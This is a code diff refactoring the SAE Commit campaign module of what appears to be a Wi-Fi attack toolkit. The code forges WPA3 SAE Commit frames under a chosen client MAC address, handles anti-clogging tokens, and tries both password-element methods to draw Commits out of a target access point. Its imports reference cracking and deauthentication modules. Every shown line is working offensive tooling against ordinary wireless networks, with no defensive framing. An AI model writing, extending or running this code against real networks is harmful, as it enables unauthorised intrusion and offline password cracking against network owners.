@@ -7,19 +7,18 @@ import asyncio
 import enum
 import logging
 import os
-import struct
 import time
 from typing import Optional
 
 from wifit3.crack import sae
 from wifit3.dot11 import build_deauth, mac_to_str, str_to_mac
 from wifit3.dot11.deauth import REASON_DEAUTH_LEAVING
+from wifit3.dot11.packet import AuthPacket, Packet
 from wifit3.dot11.rsn import SAE_AKM_SUITES
 from wifit3.dot11.sae import (AUTH_SAE, AUTH_TR_SEQ_SAE_COMMIT, GROUP_P256,
                               STATUS_ANTI_CLOGGING_TOKEN_REQUIRED,
-                              STATUS_FINITE_CYCLIC_GROUP_UNSUPPORTED,
-                              STATUS_SAE_HASH_TO_ELEMENT, SaeCommit, anti_clogging_token,
-                              build_sae_commit)
+                              STATUS_FINITE_CYCLIC_GROUP_UNSUPPORTED, PweMethod, SaeCommit,
+                              anti_clogging_token, build_sae_commit)
 from wifit3.models import AccessPoint
 from wifit3.models.access_point import MEDIATEK_CHIPSET, is_mediatek_sae
 from wifit3.wlan.array import WlanArray
@@ -30,7 +29,6 @@ from .campaign import Campaign
 
 logger = logging.getLogger(__name__)
 
-STATUS_HUNTING_AND_PECKING = 0
 _REPLY_TIMEOUT = 2.0
 _POLL_INTERVAL = 0.05
 
@@ -75,7 +73,7 @@ class SaeCommitCampaign(Campaign):
         self.station_mac: Optional[bytes] = None
         self.commit_key: Optional[str] = None       # ap.sae_commits key of the Commit we elicited
         self.fail_reason: Optional[SaeCommitFail] = None
-        self._replies: list[bytes] = []
+        self._replies: list[AuthPacket] = []
 
     @property
     def client_mac(self) -> str:
@@ -97,7 +95,7 @@ class SaeCommitCampaign(Campaign):
 
     # ---- Driver -------------------------------------------------------------
 
-    def _random_commit(self, status: int) -> SaeCommit:
+    def _random_commit(self, method: PweMethod) -> SaeCommit:
         """Our own Commit: a random scalar and a random point on the curve. The AP never checks
         them, because we never send the Confirm that would have to agree with them."""
         scalar = int.from_bytes(os.urandom(32), "big") % (sae.P256_ORDER - 2) + 2
@@ -106,27 +104,26 @@ class SaeCommitCampaign(Campaign):
             y_squared = sae.curve_y_squared(x)
             if sae.is_quadratic_residue(y_squared):
                 break
-        return SaeCommit(sender=self.station_mac, receiver=self.bssid_bytes, status=status,
+        return SaeCommit(sender=self.station_mac, receiver=self.bssid_bytes, method=method,
                          group=GROUP_P256, scalar=scalar, element_x=x,
                          element_y=sae.square_root(y_squared))
 
-    def _on_frame(self, pkt) -> None:
+    def _on_frame(self, pkt: Packet) -> None:
         """Keep the AP's Authentication frames to us; the sink parses the Commits, these are read
         only for the rejection statuses it discards."""
-        raw = pkt.raw
-        if len(raw) < 30 or raw[0] != 0xB0:
+        if not isinstance(pkt, AuthPacket):
             return
+        raw = pkt.raw
         if raw[10:16] != self.bssid_bytes or raw[4:10] != self.station_mac:
             return
-        algorithm, sequence, _ = struct.unpack_from("<HHH", raw, 24)
-        if algorithm == AUTH_SAE and sequence == AUTH_TR_SEQ_SAE_COMMIT:
-            self._replies.append(raw)
+        if pkt.algorithm == AUTH_SAE and pkt.transaction_sequence == AUTH_TR_SEQ_SAE_COMMIT:
+            self._replies.append(pkt)
 
-    def _reply_status(self, wanted: int) -> Optional[bytes]:
+    def _reply_status(self, wanted: int) -> Optional[AuthPacket]:
         """The first reply carrying ``wanted``, or None."""
-        for raw in self._replies:
-            if struct.unpack_from("<H", raw, 28)[0] == wanted:
-                return raw
+        for reply in self._replies:
+            if reply.status == wanted:
+                return reply
         return None
 
     async def _wait_for_commit(self, known: frozenset[str]) -> Optional[str]:
@@ -141,8 +138,8 @@ class SaeCommitCampaign(Campaign):
             await asyncio.sleep(_POLL_INTERVAL)
         return None
 
-    async def _elicit(self, iface: WlanInterface, status: int) -> Optional[str]:
-        """One Commit at ``status``, resent once carrying the anti-clogging token when the AP asks
+    async def _elicit(self, iface: WlanInterface, method: PweMethod) -> Optional[str]:
+        """One Commit at ``method``, resent once carrying the anti-clogging token when the AP asks
         for one. Always leaves ``fail_reason`` set when it comes back empty-handed."""
         token = b""
         for attempt in (1, 2):
@@ -150,7 +147,7 @@ class SaeCommitCampaign(Campaign):
                 return None
             known = frozenset(self.ap.sae_commits)
             self._replies.clear()
-            await iface.send_no_wait(build_sae_commit(self._random_commit(status), token))
+            await iface.send_no_wait(build_sae_commit(self._random_commit(method), token))
             found = await self._wait_for_commit(known)
             if found is not None:
                 return found
@@ -199,20 +196,20 @@ class SaeCommitCampaign(Campaign):
                 return
             iface.register_rx_callback(self._on_frame)
             try:
-                for status in (STATUS_HUNTING_AND_PECKING, STATUS_SAE_HASH_TO_ELEMENT):
+                for method in (PweMethod.HUNT_AND_PECK, PweMethod.HASH_TO_ELEMENT):
                     if self.stopped:
                         return
-                    label = "hunting-and-pecking" if status == STATUS_HUNTING_AND_PECKING \
+                    label = "hunting-and-pecking" if method == PweMethod.HUNT_AND_PECK \
                         else "hash-to-element"
                     self.log(treelog.branch(f"Commit [dim bold]({label}, "
                                             f"as {self.client_mac})[/dim bold]"))
-                    logger.info("[SAE] Commit status %s to %s as %s", status, self.ap.bssid,
+                    logger.info("[SAE] Commit status %s to %s as %s", method, self.ap.bssid,
                                 self.client_mac)
-                    self.commit_key = await self._elicit(iface, status)
+                    self.commit_key = await self._elicit(iface, method)
                     if self.commit_key is not None:
                         self.fail_reason = None
                         logger.info("[SAE] %s answered with a Commit (status %s)",
-                                    self.ap.bssid, status)
+                                    self.ap.bssid, method)
                         return
                     if self.stopped or self.fail_reason is SaeCommitFail.NO_GROUP_19:
                         return
